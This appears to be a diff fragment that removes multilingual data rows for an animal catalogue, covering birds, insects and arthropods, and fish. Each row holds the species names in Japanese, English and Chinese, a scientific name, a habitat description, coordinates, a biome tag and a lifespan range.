-      ["golden_eagle", "イヌワシ", "Golden Eagle", "金雕", "Aquila chrysaetos", "鳥類", "日本アルプス・雲上の稜線", "Japanese Alps Cloud Ridge", "日本阿尔卑斯云海山脊", "36.5° N, 137.6° E", "forest", "bird_soar", "年", 25, 35],
-      ["emperor_penguin", "コウテイペンギン", "Emperor Penguin", "帝企鹅", "Aptenodytes forsteri", "鳥類", "南極大陸・極夜の氷原", "Antarctic Polar Night Ice", "南极大陆极夜冰原", "77.0° S, 166.0° E", "arctic", "bird_small", "年", 20, 28],
-      ["shoebill", "ハシビロコウ", "Shoebill", "鲸头鹳", "Balaeniceps rex", "鳥類", "ウガンダ・パピルスの大湿原", "Ugandan Papyrus Wetlands", "乌干达纸莎草大湿原", "1.5° N, 32.5° E", "river", "bird_soar", "年", 30, 40],
-      ["toco_toucan", "オニオオハシ", "Toco Toucan", "托哥巨嘴鸟", "Ramphastos toco", "鳥類", "南米・果実が実る熱帯の森", "South American Fruiting Jungle", "南美果实累累热带林", "15.0° S, 55.0° W", "forest", "bird_small", "年", 15, 20],
-      ["scarlet_macaw", "コンゴウインコ", "Scarlet Macaw", "绯红金刚鹦鹉", "Ara macao", "鳥類", "ペルー・アマゾン川岸の崖", "Peruvian Amazon Clay Cliffs", "秘鲁亚马逊河岸悬崖", "12.8° S, 69.3° W", "forest", "bird_soar", "年", 40, 55],
-      ["kiwi", "キーウィ", "Brown Kiwi", "几维鸟", "Apteryx mantelli", "鳥類", "ニュージーランド・月光のシダ森", "New Zealand Moonlit Fern Woods", "新西兰月光蕨类森林", "39.0° S, 175.0° E", "forest", "bird_small", "年", 25, 40],
-      ["kakapo", "カカポ（フクロウオウム）", "Kakapo", "鸮鹦鹉", "Strigops habroptilus", "鳥類", "ニュージーランド・離島の苔森", "New Zealand Island Moss Forest", "新西兰离岛苔藓森林", "46.4° S, 167.6° E", "forest", "bird_small", "年", 60, 80],
-      ["lyrebird", "コトドリ", "Superb Lyrebird", "华丽琴鸟", "Menura novaehollandiae", "鳥類", "オーストラリア・シダ渓谷の森", "Australian Fern Gully Woods", "澳大利亚蕨类溪谷森林", "37.8° S, 145.3° E", "forest", "bird_soar", "年", 20, 30],
-      ["resplendent_quetzal", "ケツァール", "Resplendent Quetzal", "凤尾绿咬鹃", "Pharomachrus mocinno", "鳥類", "コスタリカ・虹のかかる雲霧林", "Costa Rican Rainbow Cloud Forest", "哥斯达黎加彩虹云雾林", "10.3° N, 84.8° W", "forest", "bird_soar", "年", 15, 22],
-      ["secretary_bird", "ヘビクイワシ", "Secretarybird", "蛇鹫", "Sagittarius serpentarius", "鳥類", "南アフリカ・朝の光差すサバンナ", "South African Morning Savanna", "南非晨光洒落的草原", "25.0° S, 28.0° E", "savanna", "bird_soar", "年", 14, 18],
-      ["pelican", "モモイロペリカン", "Great White Pelican", "白鹈鹕", "Pelecanus onocrotalus", "鳥類", "ギリシャ・朝霧晴れる静かな湖", "Greek Morning Mist Lake", "希腊晨雾消散的宁静湖泊", "40.8° N, 21.1° E", "river", "bird_soar", "年", 25, 35],
-      ["crested_ibis", "トキ", "Crested Ibis", "朱鹮", "Nipponia nippon", "鳥類", "佐渡島・棚田と里山の空", "Sado Island Terraced Fields Sky", "佐渡岛梯田与里山天空", "38.0° N, 138.4° E", "river", "bird_soar", "年", 20, 28],
-      ["japanese_white_wagtail", "ハクセキレイ", "White Wagtail", "白鹡鸰", "Motacilla alba", "鳥類", "水辺の石畳・朝露光る河原", "Dewy Riverside Cobblestones", "水畔石板与晨露河滩", "35.6° N, 139.6° E", "urban", "bird_small", "年", 4, 7],
-      ["great_horned_owl", "アメリカワシミミズク", "Great Horned Owl", "大雕鸮", "Bubo virginianus", "鳥類", "北米・満月照らす針葉樹林", "North American Moonlit Conifers", "北美满月照耀的针叶林", "45.0° N, 110.0° W", "forest", "bird_soar", "年", 18, 25],
-      ["condor", "アンデスコンドル", "Andean Condor", "安第斯神鹰", "Vultur gryphus", "鳥類", "パタゴニア・氷河と断崖の大空", "Patagonian Glacier & Cliff Skies", "巴塔哥尼亚冰川与断崖高空", "50.5° S, 73.0° W", "arctic", "bird_soar", "年", 50, 70],
-      ["ostrich", "ダチョウ", "Common Ostrich", "鸵鸟", "Struthio camelus", "鳥類", "ナミビア・赤土の大草原", "Namibian Red Earth Plains", "纳米比亚红土大草原", "22.0° S, 18.0° E", "savanna", "quad_grace", "年", 30, 40],
-      ["emu", "エミュー", "Emu", "鸸鹋", "Dromaius novaehollandiae", "鳥類", "オーストラリア・ユーカリの荒野", "Australian Acacia Outback", "澳大利亚桉树与金合欢荒野", "30.0° S, 142.0° E", "savanna", "quad_grace", "年", 15, 20],
-      ["cassowary", "ヒクイドリ", "Southern Cassowary", "南方鹤鸵", "Casuarius casuarius", "鳥類", "クイーンズランド・太古の熱帯雨林", "Queensland Ancient Rainforest", "昆士兰太古热带雨林", "16.2° S, 145.4° E", "forest", "quad_grace", "年", 30, 40],
-      ["frigatebird", "グンカンドリ", "Magnificent Frigatebird", "丽色军舰鸟", "Fregata magnificens", "鳥類", "ガラパゴス・貿易風の青い外洋", "Galápagos Trade Wind Skies", "加拉帕戈斯信风外洋上空", "0.5° S, 90.5° W", "ocean", "bird_soar", "年", 25, 35],
-      ["booby", "アオアシカツオドリ", "Blue-footed Booby", "蓝脚鲣鸟", "Sula nebouxii", "鳥類", "ガラパゴス・溶岩海岸と青い海", "Galápagos Lava Coast & Blue Sea", "加拉帕戈斯熔岩海岸与蓝海", "0.8° S, 89.5° W", "ocean", "bird_soar", "年", 15, 20],
-      ["spoonbill", "クロツラヘラサギ", "Black-faced Spoonbill", "黑脸琵鹭", "Platalea minor", "鳥類", "有明海・夕陽染まる干潟", "Ariake Sea Sunset Tidal Flats", "有明海晚霞染红的滩涂", "33.0° N, 130.3° E", "river", "bird_soar", "年", 15, 22],
-      ["bird_of_paradise", "フウチョウ（極楽鳥）", "Greater Bird-of-Paradise", "大极乐鸟", "Paradisaea apoda", "鳥類", "ニューギニア・雲霧の熱帯林", "New Guinea Cloud Rainforest", "新几内亚云雾热带林", "5.5° S, 141.5° E", "forest", "bird_soar", "年", 15, 25],
-      ["woodpecker", "アカゲラ", "Great Spotted Woodpecker", "大斑啄木鸟", "Dendrocopos major", "鳥類", "日本の落葉広葉樹林・カラマツ林", "Japanese Larch & Deciduous Woods", "日本落叶阔叶林与落叶松林", "36.3° N, 138.6° E", "forest", "bird_small", "年", 6, 10],
-      ["dipper", "カワガラス", "Brown Dipper", "褐河乌", "Cinclus pallasii", "鳥類", "日本の渓流・水しぶき舞う岩場", "Japanese Splashing Mountain Stream", "日本水花飞溅的溪流岩场", "35.8° N, 138.8° E", "river", "bird_small", "年", 5, 8],
-      ["ptarmigan", "ライチョウ", "Rock Ptarmigan", "岩雷鸟", "Lagopus muta", "鳥類", "立山連峰・雲上のハイマツ帯", "Tateyama Alpine Pine Zone", "立山连峰云上偃松带", "36.5° N, 137.6° E", "arctic", "bird_small", "年", 6, 10],
-      ["snow_bunting", "ユキホオジロ", "Snow Bunting", "雪鹀", "Plectrophenax nivalis", "鳥類", "北極圏・短い夏の草地", "Arctic Short Summer Meadow", "北极圈短暂夏日草地", "70.0° N, 50.0° W", "arctic", "bird_small", "年", 5, 8],
-      ["storm_petrel", "コシジロウミツバメ", "Leach's Storm Petrel", "白腰叉尾海燕", "Hydrobates leucorhous", "鳥類", "北大西洋・波しぶき踊る外洋", "North Atlantic Spraying Waves", "北大西洋浪花跃动的外洋", "55.0° N, 30.0° W", "ocean", "bird_small", "年", 20, 30],
-      ["oriole", "コウライウグイス", "Black-naped Oriole", "黑枕黄鹂", "Oriolus chinensis", "鳥類", "東アジア・新緑の柳並木", "East Asian Fresh Green Willows", "东亚新绿柳树林荫", "37.5° N, 127.0° E", "forest", "bird_small", "年", 7, 11],
-      ["bee_eater", "ヨーロッパハチクイ", "European Bee-eater", "黄喉蜂虎", "Merops apiaster", "鳥類", "スペイン・黄金色の草原と川岸", "Spanish Golden Plains & Riverbank", "西班牙金色草原与河岸", "38.0° N, 4.0° W", "savanna", "bird_small", "年", 6, 10],
-      ["cormorant", "カワウ", "Great Cormorant", "普通鸬鹚", "Phalacrocorax carbo", "鳥類", "日本の湖畔・朝霧晴れる水辺", "Japanese Misty Lakeside", "日本晨雾消散的湖畔水边", "35.2° N, 136.1° E", "river", "bird_soar", "年", 15, 22],
-      ["stork", "コウノトリ", "Oriental Stork", "东方白鹳", "Ciconia boyciana", "鳥類", "豊岡・水田と湿原の穏やかな空", "Toyooka Paddy & Wetland Skies", "丰冈水田与湿原宁静天空", "35.5° N, 134.8° E", "river", "bird_soar", "年", 25, 35],
-
-      // 昆虫・節足動物 (35種)
-      ["atlas_moth", "ヨナグニサン", "Atlas Moth", "皇蛾（乌桕大蚕蛾）", "Attacus atlas", "昆虫・節足動物", "与那国島・亜熱帯の夜霧の森", "Yonaguni Subtropical Night Forest", "与那国岛亚热带夜雾森林", "24.4° N, 123.0° E", "forest", "insect_fly", "日", 5, 10],
-      ["luna_moth", "オオミズアオ", "Japanese Luna Moth", "长尾水青蛾", "Actias artemis", "昆虫・節足動物", "日本の初夏の雑木林・月夜の森", "Early Summer Moonlit Woods", "日本初夏月夜杂木林", "35.7° N, 139.4° E", "forest", "insect_fly", "日", 7, 12],
-      ["morpho_butterfly", "モルフォチョウ", "Blue Morpho", "大蓝闪蝶", "Morpho menelaus", "昆虫・節足動物", "アマゾン熱帯雨林・木漏れ日の川辺", "Amazon Sunlit Riverbank", "亚马逊雨林斑驳阳光河畔", "3.5° S, 62.0° W", "forest", "insect_fly", "ヶ月", 3, 5],
-      ["chestnut_tiger", "アサギマダラ", "Chestnut Tiger Butterfly", "大绢斑蝶", "Parantica sita", "昆虫・節足動物", "日本の高原・秋風のフジバカマ畑", "Japanese Autumn Highland Flowers", "日本高原秋风泽兰花田", "36.1° N, 138.2° E", "forest", "insect_fly", "ヶ月", 4, 6],
-      ["jewel_beetle", "ヤマトタマムシ", "Japanese Jewel Beetle", "吉丁虫", "Chrysochroa fulgidissima", "昆虫・節足動物", "日本の夏の雑木林・陽光のエノキ", "Summer Sunlit Hackberry Treetops", "日本夏日阳光朴树梢", "35.5° N, 139.3° E", "forest", "insect_crawl", "ヶ月", 2, 3],
-      ["giant_stag_beetle", "オオクワガタ", "Japanese Giant Stag Beetle", "大锹形虫", "Dorcus hopei binodulosus", "昆虫・節足動物", "日本の古いクヌギ林・樹液の幹", "Ancient Japanese Oak Woods", "日本古老栎树林", "35.8° N, 138.5° E", "forest", "insect_crawl", "年", 3, 5],
-      ["rhinoceros_beetle", "カブトムシ", "Japanese Rhinoceros Beetle", "独角仙", "Trypoxylus dichotomus", "昆虫・節足動物", "日本の里山・月明かりのクヌギ", "Satoyama Moonlit Oak Tree", "日本里山月光栎树干", "35.6° N, 139.4° E", "forest", "insect_crawl", "ヶ月", 2, 3],
-      ["hercules_beetle", "ヘラクレスオオカブト", "Hercules Beetle", "长戟大兜虫", "Dynastes hercules", "昆虫・節足動物", "グアドループ島・熱帯雲霧林", "Guadeloupe Cloud Rainforest", "瓜德罗普岛热带云雾林", "16.1° N, 61.7° W", "forest", "insect_crawl", "ヶ月", 8, 14],
-      ["anax_dragonfly", "オニヤンマ", "Golden-ringed Dragonfly", "无霸勾蜓", "Anotogaster sieboldii", "昆虫・節足動物", "日本の里山の渓流・木漏れ日の道", "Satoyama Dappled Stream Path", "日本里山溪流斑驳小道", "35.7° N, 139.2° E", "river", "insect_fly", "ヶ月", 2, 3],
-      ["red_dragonfly", "アキアカネ（赤トンボ）", "Autumn Darter", "秋赤蜻", "Sympetrum frequens", "昆虫・節足動物", "日本の秋空・黄金色の稲穂の田園", "Japanese Autumn Golden Rice Fields", "日本秋空金色稻田", "36.5° N, 139.8° E", "river", "insect_fly", "ヶ月", 4, 5],
-      ["praying_mantis", "オオカマキリ", "Giant Asian Mantis", "大刀螂", "Tenodera sinensis", "昆虫・節足動物", "秋の草原・ススキが揺れる日溜まり", "Autumn Sunlit Pampas Grass", "秋日草原芒草摇曳的暖阳地", "35.6° N, 139.5° E", "savanna", "insect_crawl", "ヶ月", 6, 8],
-      ["bell_cricket", "スズムシ", "Bell Cricket", "铃虫", "Meloimorpha japonica", "昆虫・節足動物", "日本の秋の夜・月露の草むら", "Japanese Autumn Moonlit Grass", "日本秋夜月露草丛", "35.0° N, 135.7° E", "savanna", "insect_crawl", "ヶ月", 2, 3],
-      ["katydid", "クツワムシ", "Giant Katydid", "纺织娘", "Mecopoda nipponensis", "昆虫・節足動物", "初秋の草むら・夜風の里山", "Early Autumn Breezy Meadow", "初秋晚风吹拂的草丛", "35.3° N, 139.5° E", "savanna", "insect_crawl", "ヶ月", 2, 3],
-      ["honeybee", "ニホンミツバチ", "Japanese Honeybee", "东方蜜蜂", "Apis cerana japonica", "昆虫・節足動物", "里山の樹洞・四季の花々の森", "Satoyama Flower-Filled Woods", "里山树洞与四季花林", "35.4° N, 139.1° E", "forest", "insect_fly", "日", 30, 45],
-      ["bumblebee", "マルハナバチ", "Bumblebee", "熊蜂", "Bombus", "昆虫・節足動物", "高山のお花畑・朝露の高山植物", "Alpine Dewy Flower Meadow", "高山晨露花田", "36.2° N, 137.7° E", "forest", "insect_fly", "ヶ月", 1, 2],
-      ["ladybug", "ナナホシテントウ", "Seven-spot Ladybird", "七星瓢虫", "Coccinella septempunctata", "昆虫・節足動物", "春の菜の花畑・暖かい葉先", "Spring Mustard Blossom Field", "春日油菜花田暖阳叶尖", "35.7° N, 139.6° E", "savanna", "insect_crawl", "ヶ月", 3, 5],
-      ["stick_insect", "ナナフシモドキ", "Japanese Stick Insect", "竹节虫", "Baculum irregulariterdentatum", "昆虫・節足動物", "初夏の雑木林・サクラの枝先", "Early Summer Cherry Tree Branches", "初夏杂木林樱花枝头", "35.6° N, 139.4° E", "forest", "insect_crawl", "ヶ月", 4, 6],
-      ["leaf_insect", "コノハムシ", "Walking Leaf", "叶脩（叶子虫）", "Phyllium", "昆虫・節足動物", "マレーシア・雨上がりの熱帯の葉陰", "Malaysian Rain-Washed Foliage", "马来西亚雨后热带叶荫", "3.5° N, 102.5° E", "forest", "insect_crawl", "ヶ月", 5, 8],
-      ["water_strider", "アメンボ", "Water Strider", "水黾", "Aquarius paludum", "昆虫・節足動物", "静かな池の水面・睡蓮の葉", "Quiet Pond & Water Lilies", "宁静池塘水面与睡莲叶", "35.7° N, 139.5° E", "river", "insect_crawl", "ヶ月", 3, 5],
-      ["diving_beetle", "ゲンゴロウ", "Diving Beetle", "龙虱", "Cybister chinensis", "昆虫・節足動物", "里山の湧水池・水草の水底", "Satoyama Spring-Fed Pond", "里山涌水池水草水底", "36.0° N, 139.0° E", "river", "insect_crawl", "年", 2, 3],
-      ["giant_water_bug", "タガメ", "Giant Water Bug", "大田鳖", "Lethocerus deyrollei", "昆虫・節足動物", "日本の田園・夏草茂る静かな水辺", "Japanese Summer Paddy Waters", "日本田园夏草茂盛的宁静水边", "35.9° N, 140.1° E", "river", "insect_crawl", "年", 1, 2],
-      ["pill_bug", "オカダンゴムシ", "Common Pill Bug", "鼠妇（西瓜虫）", "Armadillidium vulgare", "昆虫・節足動物", "庭の石の下・湿った落ち葉の床", "Garden Stone & Damp Leaf Litter", "庭院石下湿润落叶床", "35.6° N, 139.7° E", "urban", "insect_crawl", "年", 2, 4],
-      ["earthworm", "フトミミズ", "Earthworm", "蚯蚓", "Pheretima", "昆虫・節足動物", "深い森の黒土・雨上がりの大地", "Deep Forest Rich Soil", "幽深森林黑土与雨后大地", "35.5° N, 139.0° E", "forest", "insect_crawl", "年", 2, 5],
-      ["emperor_scorpion", "ダイオウサソリ", "Emperor Scorpion", "帝王蝎", "Pandinus imperator", "昆虫・節足動物", "西アフリカ・熱帯雨林の倒木の下", "West African Rainforest Fallen Log", "西非热带雨林倒木之下", "6.5° N, 1.5° W", "forest", "insect_crawl", "年", 6, 8],
-      ["tarantula", "メキシカンレッドニー", "Mexican Redknee Tarantula", "墨西哥红膝头蜘蛛", "Brachypelma hamorii", "昆虫・節足動物", "メキシコ・乾いた低木林の巣穴", "Mexican Dry Scrubland Burrow", "墨西哥干燥灌木林巢穴", "19.0° N, 103.5° W", "savanna", "insect_crawl", "年", 20, 30],
-      ["orb_weaver", "ジョロウグモ", "Joro Spider", "络新妇（女郎蜘蛛）", "Trichonephila clavata", "昆虫・節足動物", "日本の秋の雑木林・朝露の網", "Japanese Autumn Dewy Woods", "日本秋日杂木林晨露网", "35.7° N, 139.4° E", "forest", "insect_crawl", "ヶ月", 6, 8],
-      ["peacock_spider", "ピーコックスパイダー", "Peacock Spider", "孔雀跳蛛", "Maratus volans", "昆虫・節足動物", "オーストラリア・陽射しの低木", "Australian Sunlit Shrub Leaves", "澳大利亚阳光洒落的灌木叶", "33.9° S, 151.1° E", "forest", "insect_crawl", "ヶ月", 8, 12],
-      ["hermit_crab", "オカヤドカリ", "Land Hermit Crab", "陆寄居蟹", "Coenobita", "昆虫・節足動物", "沖縄・サンゴの白砂と海岸林", "Okinawa White Coral Beach", "冲绳珊瑚白沙与海岸林", "26.5° N, 128.0° E", "ocean", "insect_crawl", "年", 15, 25],
-      ["coconut_crab", "ヤシガニ", "Coconut Crab", "椰子蟹", "Birgus latro", "昆虫・節足動物", "南のサンゴ礁の島・夜の海岸林", "Southern Coral Island Coastal Woods", "南方珊瑚礁岛屿夜色海岸林", "24.3° N, 124.1° E", "ocean", "insect_crawl", "年", 30, 50],
-      ["horseshoe_crab", "カブトガニ", "Japanese Horseshoe Crab", "中华鲎", "Tachypleus tridentatus", "昆虫・節足動物", "瀬戸内海・静かな干潟と内湾", "Seto Inland Sea Quiet Tidal Flats", "濑户内海宁静滩涂与内湾", "34.5° N, 133.5° E", "ocean", "insect_crawl", "年", 20, 30],
-      ["giant_isopod", "ダイオウグソクムシ", "Giant Isopod", "大王具足虫", "Bathynomus giganteus", "昆虫・節足動物", "メキシコ湾・水深1,000mの深海底", "Gulf of Mexico Seafloor (1,000m)", "墨西哥湾1000米冷寂深海底", "25.0° N, 90.0° W", "deepsea", "insect_crawl", "年", 25, 40],
-      ["leaf_cutter_ant", "ハキリアリ", "Leafcutter Ant", "切叶蚁", "Atta cephalotes", "昆虫・節足動物", "コスタリカ・熱帯雨林の林床", "Costa Rican Rainforest Floor", "哥斯达黎加热带雨林林床", "10.0° N, 84.0° W", "forest", "insect_crawl", "ヶ月", 3, 6],
-      ["cicada_killer", "クマバチ", "Carpenter Bee", "木蜂", "Xylocopa appendiculata", "昆虫・節足動物", "春の藤棚・甘い香りの庭", "Spring Wisteria Trellis Garden", "春日紫藤架甜香庭院", "35.7° N, 139.5° E", "urban", "insect_fly", "ヶ月", 3, 5],
-      ["atlas_beetle", "コーカサスオオカブト", "Atlas Beetle", "高加索南洋大兜虫", "Chalcosoma chiron", "昆虫・節足動物", "ジャワ島・霧と熱帯林の山森", "Java Misty Mountain Rainforest", "爪哇岛雾气与热带林山森", "7.0° S, 107.5° E", "forest", "insect_crawl", "ヶ月", 4, 7],
-      ["swallowtail", "アゲハチョウ（ナミアゲハ）", "Asian Swallowtail", "柑橘凤蝶", "Papilio xuthus", "昆虫・節足動物", "春の庭園・ミカンの葉と花畑", "Spring Citrus & Flower Garden", "春日庭院柑橘叶与花田", "35.6° N, 139.6° E", "urban", "insect_fly", "ヶ月", 1, 2],
-
-      // 魚類・海洋生物 (40種)
-      ["whale_shark", "ジンベエザメ", "Whale Shark", "鲸鲨", "Rhincodon typus", "魚類・海洋生物", "沖縄・黒潮が流れる青い外洋", "Okinawa Kuroshio Blue Waters", "冲绳黑潮流淌的蔚蓝外洋", "26.5° N, 127.8° E", "ocean", "fish", "年", 70, 100],
-      ["manta_ray", "オニイトマキエイ（マンタ）", "Giant Oceanic Manta Ray", "巨口蝠鲼", "Mobula birostris", "魚類・海洋生物", "石垣島・サンゴ礁の海", "Ishigaki Island Coral Reefs", "石垣岛珊瑚礁海域", "24.4° N, 124.1° E", "ocean", "fish", "年", 35, 50],
-      ["sunfish", "マンボウ", "Ocean Sunfish", "翻车鱼", "Mola mola", "魚類・海洋生物", "三陸沖・黒潮と親潮の豊かな海", "Sanriku Offshore Current Waters", "三陆近海黑潮与亲潮交汇之海", "39.0° N, 142.5° E", "ocean", "fish", "年", 15, 25],
-      ["coelacanth", "シーラカンス", "Coelacanth", "矛尾鱼（腔棘鱼）", "Latimeria chalumnae", "魚類・海洋生物", "コモロ諸島沖・水深200mの海底洞窟", "Comoros Seafloor Caves (200m)", "科摩罗群岛近海200米海底洞窟", "11.7° S, 43.3° E", "deepsea", "fish", "年", 60, 100],
-      ["oarfish", "リュウグウノツカイ", "Giant Oarfish", "皇带鱼", "Regalecus glesne", "魚類・海洋生物", "日本海沖・銀色の深海中層", "Sea of Japan Mid-Depths", "日本海近海深海中层", "37.0° N, 136.0° E", "deepsea", "fish", "年", 15, 25],
-      ["clownfish", "カクレクマノミ", "Ocellaris Clownfish", "眼斑双锯鱼（小丑鱼）", "Amphiprion ocellaris", "魚類・海洋生物", "サンゴ礁の浅瀬・イソギンチャク", "Coral Reef Anemone Shallows", "珊瑚礁浅滩海葵摇篮", "24.3° N, 124.0° E", "ocean", "fish", "年", 6, 10],
-      ["boxfish", "ハコフグ", "Yellow Boxfish", "粒突箱鲀", "Ostracion cubicus", "魚類・海洋生物", "奄美大島・陽光差すサンゴの庭", "Amami Oshima Sunlit Coral Garden", "奄美大岛阳光洒落的珊瑚庭院", "28.3° N, 129.4° E", "ocean", "fish", "年", 4, 8],
-      ["pufferfish", "ハリセンボン", "Porcupinefish", "刺鲀", "Diodon holocanthus", "魚類・海洋生物", "南国のサンゴ礁・穏やかなラグーン", "Tropical Coral Reef Lagoon", "南国珊瑚礁宁静潟湖", "26.2° N, 127.6° E", "ocean", "fish", "年", 8, 12],
-      ["flying_fish", "トビウオ", "Flying Fish", "飞鱼", "Exocoetidae", "魚類・海洋生物", "太平洋・貿易風の青い海面", "Pacific Trade Wind Ocean Surface", "太平洋信风吹拂的蔚蓝海面", "20.0° N, 150.0° E", "ocean", "fish", "年", 2, 4],
-      ["tuna", "クロマグロ", "Pacific Bluefin Tuna", "太平洋蓝鳍金枪鱼", "Thunnus orientalis", "魚類・海洋生物", "北太平洋・果てしない外洋の潮流", "North Pacific Open Currents", "北太平洋无垠外洋洋流", "35.0° N, 160.0° E", "ocean", "fish", "年", 15, 25],
-      ["great_white_shark", "ホホジロザメ", "Great White Shark", "大白鲨", "Carcharodon carcharias", "魚類・海洋生物", "南アフリカ・ケープ沖の豊かな海", "Cape Offshore Waters, South Africa", "南非开普近海冷冽丰饶之海", "34.5° S, 19.3° E", "ocean", "fish", "年", 40, 70],
-      ["hammerhead_shark", "アカシュモクザメ", "Scalloped Hammerhead", "路氏双髻鲨", "Sphyrna lewini", "魚類・海洋生物", "与那国島沖・冬の青く澄んだ外洋", "Yonaguni Clear Winter Offshore", "与那国岛近海冬日澄澈外洋", "24.4° N, 122.9° E", "ocean", "fish", "年", 25, 35],
-      ["spotted_garden_eel", "チンアナゴ", "Spotted Garden Eel", "哈氏异康吉鳗", "Heteroconger hassi", "魚類・海洋生物", "沖縄・白いサンゴ砂の海底", "Okinawa White Coral Sand Seafloor", "冲绳阳光摇曳的白色珊瑚砂海底", "26.3° N, 127.7° E", "ocean", "fish", "年", 5, 10],
-      ["mudskipper", "トビハゼ", "Shuttles Hoppfish", "弹涂鱼", "Periophthalmus modestus", "魚類・海洋生物", "有明海・潮が引いた太陽の干潟", "Ariake Sea Sunlit Tidal Flats", "有明海退潮后的阳光滩涂", "33.1° N, 130.2° E", "river", "fish", "年", 3, 5],
-      ["ayu", "アユ（香魚）", "Ayu Sweetfish", "香鱼", "Plecoglossus altivelis", "魚類・海洋生物", "長良川・苔むした石と透明な清流", "Nagara River Crystal Stream", "长良川苔藓石与清澈溪流", "35.5° N, 136.8° E", "river", "fish", "年", 1, 1],
-      ["char", "イワナ（岩魚）", "Japanese Char", "远东红点鲑", "Salvelinus leucomaenis", "魚類・海洋生物", "日本の源流域・雪解け水の渓流", "Japanese Snowmelt Headwaters", "日本源流域雪融清冷溪流", "36.4° N, 137.8° E", "river", "fish", "年", 6, 10],
-      ["koi", "ニシキゴイ", "Koi Carp", "锦鲤", "Cyprinus rubrofuscus", "魚類・海洋生物", "新潟・山古志の湧水が注ぐ静かな池", "Yamakoshi Spring Pond, Niigata", "新潟山古志涌泉注入的宁静池塘", "37.3° N, 138.8° E", "river", "fish", "年", 40, 70],
-      ["electric_eel", "デンキウナギ", "Electric Eel", "电鳗", "Electrophorus electricus", "魚類・海洋生物", "アマゾン川・水没林の黒水", "Amazon Flooded Forest Blackwater", "亚马逊河水没林静谧黑水", "3.2° S, 60.5° W", "river", "fish", "年", 15, 22],
-      ["pirarucu", "ピラルクー", "Arapaima (Pirarucu)", "巨骨舌鱼", "Arapaima gigas", "魚類・海洋生物", "アマゾン川・睡蓮浮かぶ広大な湖沼", "Amazon Water-Lily Lagoons", "亚马逊河睡莲漂浮的广阔湖沼", "3.0° S, 64.0° W", "river", "fish", "年", 20, 30],
-      ["sturgeon", "チョウザメ", "Beluga Sturgeon", "欧洲鳇", "Huso huso", "魚類・海洋生物", "カスピ海・大河が注ぐ深い汽水域", "Caspian Sea Deep Estuary", "里海大河注入的深邃汽水域", "45.0° N, 49.0° E", "river", "fish", "年", 60, 100],
-      ["moray_eel", "ウツボ", "Moray Eel", "海鳝", "Muraenidae", "魚類・海洋生物", "伊豆半島・岩礁の隙間の隠れ家", "Izu Peninsula Rocky Reef Crevice", "伊豆半岛岩礁缝隙隐蔽处", "34.9° N, 139.1° E", "ocean", "fish", "年", 15, 25],
-      ["lionfish", "ミノカサゴ", "Red Lionfish", "魔鬼蓑鲉", "Pterois volitans", "魚類・海洋生物", "沖縄・サンゴ礁の影落ちる青い海", "Okinawa Shaded Coral Reef", "冲绳珊瑚礁光影交错的蓝海", "26.4° N, 127.7° E", "ocean", "fish", "年", 10, 15],
-      ["cuttlefish", "コウイカ", "Common Cuttlefish", "墨鱼（乌贼）", "Sepia officinalis", "魚類・海洋生物", "地中海・海草揺れる明るい砂地", "Mediterranean Seagrass Sandbed", "地中海海草摇曳的明亮沙底", "39.0° N, 3.0° E", "ocean", "fish", "年", 1, 2],
-      ["giant_pacific_octopus", "ミズダコ", "Giant Pacific Octopus", "北太平洋巨型章鱼", "Enteroctopus dofleini", "魚類・海洋生物", "北海道・冷たく豊かな北の海の岩場", "Hokkaido Cold Northern Reefs", "北海道冰冷丰饶的北海岩场", "43.3° N, 145.6° E", "ocean", "fish", "年", 3, 5],
-      ["colossal_squid", "ダイオウホウズキイカ", "Colossal Squid", "大王酸浆鱿", "Mesonychoteuthis hamiltoni", "魚類・海洋生物", "南極深海・水深2,000mの氷海", "Antarctic Abyssal Sea (2,000m)", "南极深海2000米漆黑冰海", "68.0° S, 170.0° W", "deepsea", "fish", "年", 5, 10],
-      ["barreleye", "デメニギス", "Barreleye Fish", "管眼鱼", "Macropinna microstoma", "魚類・海洋生物", "カリフォルニア沖・水深700mの深海", "California Deep Sea (700m)", "加利福尼亚近海700米深海", "36.7° N, 122.1° W", "deepsea", "fish", "年", 8, 12],
-      ["gulper_eel", "フクロウナギ", "Pelican Eel", "宽咽鱼", "Eurypharynx pelecanoides", "魚類・海洋生物", "大西洋深海・水深2,000mの闇の海", "Atlantic Abyssal Waters (2,000m)", "大西洋深海2000米幽暗之海", "30.0° N, 45.0° W", "deepsea", "fish", "年", 10, 15],
-      ["dragonfish", "ホウライエソ", "Viperfish", "蝰鱼", "Chauliodus sloani", "魚類・海洋生物", "深海・水深1,500mの青白い闇", "Abyssal Bioluminescent Depths (1,500m)", "深海1500米幽蓝微光之暗", "25.0° N, 140.0° E", "deepsea", "fish", "年", 15, 25],
-      ["blobfish", "ニュウドウカジカ", "Blobfish", "水滴鱼", "Psychrolutes marcidus", "魚類・海洋生物", "タスマニア沖・水深1,000mの深海底", "Tasmanian Deep Seafloor (1,000m)", "塔斯马尼亚近海1000米深海底", "43.0° S, 148.0° E", "deepsea", "fish", "年", 15, 25],
-      ["goblin_shark", "ミツクリザメ", "Goblin Shark", "欧氏尖吻鲛", "Mitsukurina owstoni", "魚類・海洋生物", "相模湾・深い海底谷の淵", "Sagami Bay Submarine Canyon", "相模湾幽深海底峡谷之渊", "35.1° N, 139.3° E", "deepsea", "fish", "年", 25, 35],
-      ["frilled_shark", "ラブカ", "Frilled Shark", "皱鳃鲨", "Chlamydoselachus anguineus", "魚類・海洋生物", "駿河湾・水深800mの静かな深海", "Suruga Bay Deep Waters (800m)", "骏河湾800米静谧深海", "34.8° N, 138.6° E", "deepsea", "fish", "年", 20, 30],
-      ["leafy_seadragon", "リーフィーシードラゴン", "Leafy Seadragon", "叶海龙", "Phycodurus eques", "魚類・海洋生物", "南オーストラリア・海藻茂る浅瀬", "South Australian Kelp Shallows", "南澳大利亚海藻茂盛浅滩", "35.5° S, 138.6° E", "ocean", "fish", "年", 7, 10],
-      ["mandarinfish", "ニシキテグリ", "Mandarinfish", "花斑连鳍䲗（麒麟鱼）", "Synchiropus splendidus", "魚類・海洋生物", "パラオ・夕暮れのサンゴ礁", "Palau Twilight Coral Reef", "帕劳黄昏珊瑚礁浅滩", "7.2° N, 134.4° E", "ocean", "fish", "年", 6, 10],
-      ["betta", "ベタ（闘魚）", "Siamese Fighting Fish", "泰国斗鱼", "Betta splendens", "魚類・海洋生物", "タイ・水草と蓮の葉の静かな水田", "Thailand Lotus & Paddy Waters", "泰国水草与莲叶静谧水田", "14.0° N, 100.5° E", "river", "fish", "年", 3, 5],
